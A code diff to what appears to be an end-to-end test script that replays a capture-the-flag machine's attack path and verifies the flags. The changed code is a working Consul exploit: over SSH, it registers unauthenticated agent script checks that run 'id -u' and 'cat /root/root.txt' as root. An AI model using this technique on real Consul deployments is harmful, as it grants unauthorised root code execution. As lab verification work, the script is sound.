@@ -65,33 +65,30 @@ def ssh(command: str, password: str) -> str:
     return result.stdout.strip()
 
 
-def register_service_check(service_id: str, args: list[str], password: str, consul_key: str) -> str:
-    service = {
-        "Name": service_id,
-        "Address": "127.0.0.1",
-        "Port": 4444,
-        "Check": {
-            "Args": args,
-            "Interval": "2s",
-        },
+def register_script_check(check_id: str, args: list[str], password: str) -> str:
+    check = {
+        "ID": check_id,
+        "Name": check_id,
+        "Args": args,
+        "Interval": "2s",
+        "Timeout": "999s",
     }
-    payload = base64.b64encode(json.dumps(service).encode("utf-8")).decode("ascii")
+    payload = base64.b64encode(json.dumps(check).encode("utf-8")).decode("ascii")
     remote = (
         "printf %s " + payload
         + " | base64 -d | curl -fsS -X PUT "
-        + "-H 'X-Consul-Token: " + consul_key + "' "
         + "-H 'Content-Type: application/json' --data-binary @- "
-        + "http://127.0.0.1:8500/v1/agent/service/register >/dev/null; "
-        + "sleep 3; curl -fsS -H 'X-Consul-Token: " + consul_key + "' http://127.0.0.1:8500/v1/agent/checks"
+        + "http://127.0.0.1:8500/v1/agent/check/register >/dev/null"
     )
-    checks = json.loads(ssh(remote, password))
-    matching = [
-        item for item in checks.values()
-        if item.get("ServiceName") == service_id
-    ]
-    require(bool(matching), "Consul did not register the service check")
-    return str(matching[0].get("Output", "")).strip()
+    ssh(remote, password)
 
+    for _ in range(10):
+        checks = json.loads(ssh("curl -fsS http://127.0.0.1:8500/v1/agent/checks", password))
+        result = checks.get(check_id)
+        if result and result.get("Output"):
+            return str(result["Output"]).strip()
+        time.sleep(2)
+    raise AssertionError("Consul did not execute the registered script check")
 
 def main() -> None:
     # Recon starts with the default HTTP host, then follows the business site.
@@ -285,19 +282,18 @@ def main() -> None:
     require(len(base64.b64decode(consul_key, validate=True)) == 32,
             "Consul gossip encryption key was not a valid 32-byte base64 key")
 
-    # Register real services with embedded script checks through the same
-    # Consul Agent endpoint used by the original machine. The original PoC
-    # passes the discovered gossip key in X-Consul-Token; the default-allow
-    # ACL policy permits the request and the root-owned agent runs the check.
-    uid_output = register_service_check(
-        "heal-e2e-uid-service", ["/usr/bin/id", "-u"], db_password, consul_key
+    # The gossip key only protects agent-to-agent gossip; it is not an ACL token.
+    # The original machine's legacy ACL default policy is allow, so the local
+    # Agent API accepts an unauthenticated script-check registration.
+    uid_output = register_script_check(
+        "heal-e2e-uid-check", ["/usr/bin/id", "-u"], db_password
     )
-    require(uid_output == "0", "Consul service check did not execute with root privileges")
+    require(uid_output == "0", "Consul script check did not execute with root privileges")
 
-    root_output = register_service_check(
-        "heal-e2e-root-service", ["/bin/cat", "/root/root.txt"], db_password, consul_key
+    root_output = register_script_check(
+        "heal-e2e-root-check", ["/bin/cat", "/root/root.txt"], db_password
     )
-    require(root_output == FLAGS["root"], "Consul service check did not return the Root flag")
+    require(root_output == FLAGS["root"], "Consul script check did not return the Root flag")
 
     print("PASS: fresh-target Heal path from business reconnaissance through Web, SSH User, and Consul Root.")
     print("PASS: Web/User/Root Flags exactly match the immutable release manifest.")
